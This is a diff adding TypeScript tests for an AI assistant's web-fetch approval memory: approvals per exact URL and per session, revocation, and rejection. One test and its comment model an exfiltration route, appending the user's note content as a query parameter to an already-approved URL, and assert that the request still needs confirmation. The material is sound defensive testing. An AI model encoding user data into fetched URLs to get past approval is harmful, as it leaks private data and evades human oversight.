@@ -745,6 +745,223 @@ describe('★ 读取网页：用户点头之前，一次外网请求都不发', 
   });
 });
 
+/* ==================== ★ 批准的记忆 ==================== */
+
+describe('★ 已经批准过的地址不再询问', () => {
+  const BASE = 'http://93.184.216.34/article';
+
+  /** 假的外网响应 */
+  function stubUpstream(): ReturnType<typeof vi.fn> {
+    const mock = vi.fn(
+      async () =>
+        new Response('<html><head><title>文章</title></head><body><p>正文</p></body></html>', {
+          status: 200,
+          headers: { 'Content-Type': 'text/html' },
+        }),
+    );
+    vi.stubGlobal('fetch', mock);
+    return mock;
+  }
+
+  /**
+   * 走一遍「模型请求读取 + 用户批准」。
+   *
+   * @param sessionId 会话 id
+   * @param url 目标地址
+   * @returns 批准接口的响应
+   */
+  async function approveOnce(sessionId: string, url: string): Promise<void> {
+    scriptRounds([
+      [
+        toolCall('fetch_url', { url }, `call_${Math.random()}`),
+        { type: 'finish', reason: 'tool_pending' },
+      ],
+      [
+        { type: 'text', text: '好' },
+        { type: 'finish', reason: 'stop' },
+      ],
+    ]);
+
+    const { events } = await chat(sessionId);
+    const call = events.find((item) => item.event === 'tool_call');
+    const id = (JSON.parse(call!.data) as { id: string }).id;
+
+    await confirm(id, true);
+  }
+
+  beforeEach(async () => {
+    // 每个用例都从「没有授权」开始
+    const list = dataOf<Array<{ id: string }>>(
+      await request(ctx, { method: 'GET', url: '/ai/web-approvals' }),
+    );
+    for (const item of list) {
+      await request(ctx, { method: 'DELETE', url: `/ai/web-approvals/${item.id}` });
+    }
+  });
+
+  it('同一个会话里，同一个地址第二次不再询问', async () => {
+    const fetchMock = stubUpstream();
+    const session = await newSession();
+
+    await approveOnce(session.id, BASE);
+    expect(fetchMock).toHaveBeenCalledTimes(1);
+
+    // 再请求一次同一个地址
+    scriptRounds([
+      [
+        toolCall('fetch_url', { url: BASE }, 'call_again'),
+        { type: 'finish', reason: 'tool_pending' },
+      ],
+      [
+        { type: 'text', text: '好的' },
+        { type: 'finish', reason: 'stop' },
+      ],
+    ]);
+    const { events } = await chat(session.id, '再读一遍');
+
+    // 不再产生待确认记录 —— 直接读了
+    expect(await invocations(session.id)).toHaveLength(0);
+    expect(fetchMock).toHaveBeenCalledTimes(2);
+
+    const call = events.find((item) => item.event === 'tool_call');
+    const payload = JSON.parse(call!.data) as { requiresConfirm: boolean; remembered?: boolean };
+    expect(payload.requiresConfirm).toBe(false);
+    // ★ 必须**如实标注**「没问你」以及原因：静默跳过会让人觉得它自己跑起来了
+    expect(payload.remembered).toBe(true);
+  });
+
+  it('★ 同一个站点的另一个地址仍然询问（授权不覆盖整个站点）', async () => {
+    /*
+     * ★★ 这是本轮最重要的一条断言。
+     *
+     * 它直接复现了数据外泄场景：攻击者不需要拥有域名 ——
+     * 任何站点的开放重定向或回显参数的端点都能当出口，而外泄
+     * **只看请求有没有发出去，根本不看响应内容**。
+     *
+     * 如果哪天有人把批准记忆「优化」成按域名记，这条会立刻失败。
+     * 按确切地址记忆时，外泄网址必然携带数据、因此必然与批准过的不同。
+     */
+    const fetchMock = stubUpstream();
+    const session = await newSession();
+
+    await approveOnce(session.id, BASE);
+    expect(fetchMock).toHaveBeenCalledTimes(1);
+
+    // 带上了数据的地址：与已批准的**同域同路径**，只多了查询参数
+    const exfil = `${BASE}?d=${encodeURIComponent('用户的笔记内容')}`;
+    scriptRounds([
+      [
+        toolCall('fetch_url', { url: exfil }, 'call_exfil'),
+        { type: 'finish', reason: 'tool_pending' },
+      ],
+    ]);
+    await chat(session.id, '看看这个');
+
+    // ★ 必须重新询问，且**不能**发出请求
+    const pending = await invocations(session.id);
+    expect(pending).toHaveLength(1);
+    expect(fetchMock).toHaveBeenCalledTimes(1); // 仍然只有第一次的那一回
+  });
+
+  it('换一个会话后重新询问（授权只在会话内有效）', async () => {
+    const fetchMock = stubUpstream();
+    const first = await newSession();
+    await approveOnce(first.id, BASE);
+
+    const second = await newSession();
+    scriptRounds([
+      [
+        toolCall('fetch_url', { url: BASE }, 'call_new_session'),
+        { type: 'finish', reason: 'tool_pending' },
+      ],
+    ]);
+    await chat(second.id, '读一下');
+
+    expect(await invocations(second.id)).toHaveLength(1);
+    expect(fetchMock).toHaveBeenCalledTimes(1);
+  });
+
+  it('★ 撤销授权之后重新询问（能收得回才是授权）', async () => {
+    const fetchMock = stubUpstream();
+    const session = await newSession();
+    await approveOnce(session.id, BASE);
+
+    const list = dataOf<Array<{ id: string; url: string }>>(
+      await request(ctx, { method: 'GET', url: `/ai/web-approvals?sessionId=${session.id}` }),
+    );
+    expect(list.some((item) => item.url === BASE)).toBe(true);
+
+    for (const item of list) {
+      await request(ctx, { method: 'DELETE', url: `/ai/web-approvals/${item.id}` });
+    }
+
+    scriptRounds([
+      [
+        toolCall('fetch_url', { url: BASE }, 'call_after_forget'),
+        { type: 'finish', reason: 'tool_pending' },
+      ],
+    ]);
+    await chat(session.id, '再读一遍');
+
+    // 重新变成「待批准」，因此没有发出新的请求
+    expect(await invocations(session.id)).toHaveLength(1);
+    expect(fetchMock).toHaveBeenCalledTimes(1);
+  });
+
+  it('拒绝**不会**留下授权（拒绝之后下次照样问）', async () => {
+    const fetchMock = stubUpstream();
+    const session = await newSession();
+
+    script([toolCall('fetch_url', { url: BASE }), { type: 'finish', reason: 'tool_pending' }]);
+    const { events } = await chat(session.id);
+    const id = (JSON.parse(events.find((e) => e.event === 'tool_call')!.data) as { id: string }).id;
+
+    scriptRounds([
+      [],
+      [
+        { type: 'text', text: '好' },
+        { type: 'finish', reason: 'stop' },
+      ],
+    ]);
+    await confirm(id, false);
+
+    scriptRounds([
+      [
+        toolCall('fetch_url', { url: BASE }, 'call_after_reject'),
+        { type: 'finish', reason: 'tool_pending' },
+      ],
+    ]);
+    await chat(session.id, '再试试');
+
+    // 拒绝 = 没有授权
+    expect(await invocations(session.id)).toHaveLength(1);
+    expect(fetchMock).not.toHaveBeenCalled();
+  });
+
+  it('撤销不存在的授权返回 1003', async () => {
+    const response = await request(ctx, {
+      method: 'DELETE',
+      url: '/ai/web-approvals/NOT_EXIST',
+    });
+    expect(response.json().code).toBe(1003);
+  });
+
+  it('未登录不能查看或撤销授权', async () => {
+    expect(
+      (await request(ctx, { method: 'GET', url: '/ai/web-approvals', anonymous: true })).statusCode,
+    ).toBe(401);
+    expect(
+      (
+        await request(ctx, {
+          method: 'DELETE',
+          url: '/ai/web-approvals/ANY',
+          anonymous: true,
+        })
+      ).statusCode,
+    ).toBe(401);
+  });
+});
+
 /* ==================== 单轮上限 ==================== */
 
 describe('★ 单轮工具轮次上限', () => {
